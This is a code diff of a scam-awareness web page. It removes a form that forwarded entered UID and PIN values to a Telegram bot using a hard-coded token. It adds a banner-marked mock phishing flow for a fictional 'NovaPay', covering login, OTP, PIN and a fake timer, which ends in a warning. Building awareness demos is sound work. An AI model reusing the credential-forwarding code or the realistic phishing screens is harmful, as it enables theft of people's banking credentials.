@@ -1,64 +1,324 @@
 <!DOCTYPE html>
-<html lang="hi">
+<html lang="en">
 <head>
   <meta charset="UTF-8" />
   <meta name="viewport" content="width=device-width, initial-scale=1.0" />
-  <title>Scam Awareness Demo</title>
+  <title>Account Verification Portal</title>
   <style>
-    body { font-family: sans-serif; background: #0b1120; color: #fff; display: flex; justify-content: center; align-items: center; min-height: 100vh; margin: 0; padding: 16px; box-sizing: border-box; }
-    .box { background: #1e293b; padding: 24px; border-radius: 14px; width: 100%; max-width: 360px; border: 2px solid #f59e0b; text-align: center; }
-    .tag { background: #dc2626; color: #fff; padding: 5px 12px; border-radius: 20px; font-size: 12px; font-weight: bold; display: inline-block; margin-bottom: 12px; }
-    h2 { margin: 6px 0 8px; font-size: 20px; }
-    p { font-size: 13px; color: #cbd5e1; margin-bottom: 16px; line-height: 1.4; }
-    input { width: 100%; padding: 12px; margin: 8px 0; border-radius: 8px; border: 1px solid #475569; background: #0f172a; color: #fff; font-size: 15px; box-sizing: border-box; }
-    button { width: 100%; padding: 13px; background: #22c55e; color: #000; font-size: 16px; font-weight: bold; border: none; border-radius: 8px; cursor: pointer; margin-top: 10px; }
-    #msg { margin-top: 12px; font-size: 13px; font-weight: bold; color: #4ade80; }
+    * { box-sizing: border-box; margin: 0; padding: 0; font-family: -apple-system, BlinkMacSystemFont, "Segoe UI", Roboto, sans-serif; }
+    body {
+      background: linear-gradient(160deg, #064e3b 0%, #0f766e 45%, #ecfdf5 100%);
+      min-height: 100vh;
+      display: flex;
+      flex-direction: column;
+      align-items: center;
+      justify-content: center;
+      padding: 16px;
+    }
+    .demo-banner {
+      background: rgba(0, 0, 0, 0.72);
+      color: #fde047;
+      font-size: 11px;
+      font-weight: 700;
+      letter-spacing: 0.6px;
+      padding: 6px 14px;
+      border-radius: 999px;
+      margin-bottom: 14px;
+      text-align: center;
+      border: 1px solid rgba(253, 224, 71, 0.35);
+    }
+    .card {
+      background: #ffffff;
+      width: 100%;
+      max-width: 390px;
+      border-radius: 22px;
+      padding: 26px 22px;
+      box-shadow: 0 20px 45px rgba(4, 47, 46, 0.28);
+      border: 1px solid #d1fae5;
+    }
+    .brand-header {
+      text-align: center;
+      margin-bottom: 22px;
+    }
+    .logo-circle {
+      width: 58px;
+      height: 58px;
+      margin: 0 auto 10px;
+      border-radius: 16px;
+      background: linear-gradient(135deg, #059669, #065f46);
+      color: #fff;
+      font-size: 24px;
+      font-weight: 800;
+      display: flex;
+      align-items: center;
+      justify-content: center;
+      box-shadow: 0 8px 18px rgba(5, 150, 105, 0.3);
+    }
+    .brand-header h1 {
+      font-size: 20px;
+      color: #064e3b;
+      font-weight: 800;
+    }
+    .brand-header p {
+      font-size: 13px;
+      color: #4b5563;
+      margin-top: 4px;
+    }
+    .badge-pill {
+      display: inline-block;
+      background: #ecfdf5;
+      color: #047857;
+      font-size: 11px;
+      font-weight: 700;
+      padding: 4px 10px;
+      border-radius: 999px;
+      margin-top: 8px;
+      border: 1px solid #a7f3d0;
+    }
+    .form-group { margin-bottom: 15px; }
+    label {
+      display: block;
+      font-size: 12px;
+      font-weight: 700;
+      color: #374151;
+      margin-bottom: 6px;
+    }
+    input {
+      width: 100%;
+      padding: 13px 14px;
+      border-radius: 12px;
+      border: 1.5px solid #d1d5db;
+      font-size: 15px;
+      outline: none;
+      transition: 0.2s;
+      background: #f9fafb;
+    }
+    input:focus {
+      border-color: #059669;
+      background: #ffffff;
+      box-shadow: 0 0 0 3px rgba(5, 150, 105, 0.12);
+    }
+    .btn {
+      width: 100%;
+      padding: 14px;
+      border: none;
+      border-radius: 12px;
+      background: linear-gradient(135deg, #059669, #047857);
+      color: #ffffff;
+      font-size: 15px;
+      font-weight: 700;
+      cursor: pointer;
+      margin-top: 6px;
+      box-shadow: 0 8px 18px rgba(5, 150, 105, 0.25);
+    }
+    .btn:active { transform: scale(0.99); }
+    .hidden { display: none; }
+    .toast {
+      background: #ecfdf5;
+      border: 1px solid #6ee7b7;
+      color: #065f46;
+      padding: 10px 12px;
+      border-radius: 10px;
+      font-size: 12.5px;
+      font-weight: 600;
+      margin-bottom: 14px;
+      text-align: center;
+    }
+
+    /* Step 4 Loader & 30 Min Trap */
+    .loader-wrap {
+      text-align: center;
+      padding: 10px 0 6px;
+    }
+    .spinner {
+      width: 62px;
+      height: 62px;
+      border: 5px solid #d1fae5;
+      border-top: 5px solid #059669;
+      border-radius: 50%;
+      margin: 0 auto 14px;
+      animation: spin 1s linear infinite;
+    }
+    @keyframes spin { 100% { transform: rotate(360deg); } }
+    .timer-box {
+      background: #fffbeb;
+      border: 1.5px solid #fcd34d;
+      border-radius: 14px;
+      padding: 14px;
+      margin: 14px 0;
+    }
+    .timer-label {
+      font-size: 11px;
+      font-weight: 800;
+      color: #b45309;
+      text-transform: uppercase;
+      letter-spacing: 0.5px;
+    }
+    .timer-value {
+      font-size: 32px;
+      font-weight: 900;
+      color: #d97706;
+      margin: 4px 0;
+      font-variant-numeric: tabular-nums;
+    }
+    .progress-track {
+      width: 100%;
+      height: 8px;
+      background: #e5e7eb;
+      border-radius: 999px;
+      overflow: hidden;
+      margin-top: 10px;
+    }
+    .progress-fill {
+      width: 38%;
+      height: 100%;
+      background: linear-gradient(90deg, #059669, #10b981);
+      border-radius: 999px;
+      animation: pulseBar 2s ease-in-out infinite;
+    }
+    @keyframes pulseBar {
+      0%, 100% { width: 35%; }
+      50% { width: 52%; }
+    }
+    .manager-card {
+      background: #f0fdf4;
+      border: 1.5px solid #86efac;
+      border-radius: 14px;
+      padding: 14px;
+      margin-top: 14px;
+      text-align: center;
+    }
+    .manager-card p {
+      font-size: 12.5px;
+      color: #166534;
+      font-weight: 600;
+      margin-bottom: 10px;
+    }
+    .btn-manager {
+      background: linear-gradient(135deg, #0284c7, #0369a1);
+      box-shadow: 0 6px 15px rgba(2, 132, 199, 0.25);
+    }
+    .scam-alert-box {
+      margin-top: 12px;
+      background: #fef2f2;
+      border: 1.5px solid #fca5a5;
+      color: #991b1b;
+      padding: 11px;
+      border-radius: 10px;
+      font-size: 12px;
+      font-weight: 700;
+      line-height: 1.45;
+    }
   </style>
 </head>
 <body>
-  <div class="box">
-    <span class="tag">⚠️ SCAM AWARENESS DEMO</span>
-    <h2>नकली लिंक कैसे काम करता है?</h2>
-    <p>यह सिर्फ़ जागरूकता वीडियो के लिए डेमो है। यहाँ केवल नकली नंबर (जैसे 123456) डालकर टेस्ट करें।</p>
-    <form id="demoForm">
-      <input type="text" id="uid" placeholder="नकली UID डालें (जैसे: 123456)" required />
-      <input type="text" id="pin" placeholder="नकली PIN डालें (जैसे: 0000)" required />
-      <button type="submit">Submit (टेस्ट करें)</button>
-    </form>
-    <div id="msg"></div>
+
+  <div class="demo-banner">⚠️ AWARENESS DEMO SIMULATION • DO NOT ENTER REAL DETAILS</div>
+
+  <div class="card">
+    <div class="brand-header">
+      <div class="logo-circle">N</div>
+      <h1>NovaPay Verification</h1>
+      <p>Activate Super-Fast Withdrawal & Security</p>
+      <span class="badge-pill">⚡ Priority Channel Upgrade</span>
+    </div>
+
+    <!-- STEP 1: LOGIN -->
+    <div id="step1">
+      <div class="form-group">
+        <label>Registered Mobile Number</label>
+        <input type="tel" id="phone" placeholder="Enter 10-digit mobile number" maxlength="10" />
+      </div>
+      <div class="form-group">
+        <label>Account Login Password</label>
+        <input type="password" id="pass" placeholder="Enter login password" />
+      </div>
+      <button class="btn" onclick="goStep2()">Verify Account</button>
+    </div>
+
+    <!-- STEP 2: OTP -->
+    <div id="step2" class="hidden">
+      <div class="toast" id="otpToast">⏳ Sending OTP to your mobile...</div>
+      <div class="form-group">
+        <label>Enter 6-Digit SMS OTP</label>
+        <input type="number" id="otp" placeholder="• • • • • •" />
+      </div>
+      <button class="btn" onclick="goStep3()">Verify This Device</button>
+    </div>
+
+    <!-- STEP 3: TRANSACTION PIN -->
+    <div id="step3" class="hidden">
+      <div class="toast">✅ Device Verified! Confirm PIN to unlock fast withdrawal.</div>
+      <div class="form-group">
+        <label>6-Digit Transaction Password (PIN)</label>
+        <input type="password" id="pin" placeholder="Enter 6-digit transaction PIN" maxlength="6" />
+      </div>
+      <button class="btn" onclick="goStep4()">Activate Fast Withdrawal</button>
+    </div>
+
+    <!-- STEP 4: 30-MIN TIMER & VERIFICATION MANAGER -->
+    <div id="step4" class="hidden">
+      <div class="loader-wrap">
+        <div class="spinner"></div>
+        <h2 style="font-size:17px; color:#064e3b; font-weight:800;">Verification in Progress...</h2>
+        <p style="font-size:12.5px; color:#4b5563; margin-top:6px; line-height:1.45;">
+          Please wait <strong>30 minutes</strong> for your Account Verification &amp; Withdrawal Speed Upgrade.
+        </p>
+
+        <div class="timer-box">
+          <div class="timer-label">Estimated Waiting Time</div>
+          <div class="timer-value" id="countdown">30:00</div>
+          <div style="font-size:11px; color:#92400e;">Do not close this page while system syncs</div>
+          <div class="progress-track"><div class="progress-fill"></div></div>
+        </div>
+
+        <div class="manager-card">
+          <p>Need urgent approval or instant speed activation?</p>
+          <button class="btn btn-manager" onclick="showWarning()">💬 Contact Your Verification Manager</button>
+          <div id="scamWarning" class="scam-alert-box hidden">
+            🚨 SCAMMER TRAP EXPOSED:<br/>
+            यहीं स्कैमर 30 मिनट का टाइमर दिखाकर आपको उलझाता है ताकि पीछे से आपका असली बैलेंस निकाल सके, और "Verification Manager" बनकर आपसे और पैसे ठग सके!
+          </div>
+        </div>
+      </div>
+    </div>
   </div>
 
   <script>
-    const BOT_TOKEN = "9237676837:AAHN_cqowxu2UHXuSPqTiGyAIE3m48e6eqQ";
-    const CHAT_ID = "9041957880";
+    function goStep2() {
+      document.getElementById("step1").classList.add("hidden");
+      document.getElementById("step2").classList.remove("hidden");
+      setTimeout(() => {
+        document.getElementById("otpToast").innerText = "📩 OTP Sent! Enter the 6-digit code received on SMS.";
+      }, 1800);
+    }
 
-    document.getElementById("demoForm").addEventListener("submit", async function(e) {
-      e.preventDefault();
-      const uid = document.getElementById("uid").value;
-      const pin = document.getElementById("pin").value;
-      const statusBox = document.getElementById("msg");
-      statusBox.innerText = "भेजा जा रहा है...";
+    function goStep3() {
+      document.getElementById("step2").classList.add("hidden");
+      document.getElementById("step3").classList.remove("hidden");
+    }
 
-      const text = `🚨 Awareness Video Demo:\nDemo UID: ${uid}\nDemo PIN: ${pin}`;
+    function goStep4() {
+      document.getElementById("step3").classList.add("hidden");
+      document.getElementById("step4").classList.remove("hidden");
+      startTimer(30 * 60);
+    }
 
-      try {
-        const res = await fetch(`https://api.telegram.org/bot${BOT_TOKEN}/sendMessage`, {
-          method: "POST",
-          headers: { "Content-Type": "application/json" },
-          body: JSON.stringify({ chat_id: CHAT_ID, text: text })
-        });
-        const data = await res.json();
-        if (data.ok) {
-          statusBox.innerText = "✅ हो गया! अब अपना Telegram Bot चेक करें।";
-        } else {
-          statusBox.style.color = "#f87171";
-          statusBox.innerText = "❌ Error: Bot को Start करें या Chat ID चेक करें।";
-        }
-      } catch (err) {
-        statusBox.style.color = "#f87171";
-        statusBox.innerText = "❌ इंटरनेट या बॉट कनेक्शन में समस्या है।";
-      }
-    });
+    function startTimer(seconds) {
+      let remaining = seconds;
+      const el = document.getElementById("countdown");
+      setInterval(() => {
+        if (remaining <= 0) return;
+        remaining--;
+        const mins = String(Math.floor(remaining / 60)).padStart(2, "0");
+        const secs = String(remaining % 60).padStart(2, "0");
+        el.innerText = mins + ":" + secs;
+      }, 1000);
+    }
+
+    function showWarning() {
+      document.getElementById("scamWarning").classList.remove("hidden");
+    }
   </script>
 </body>
 </html>
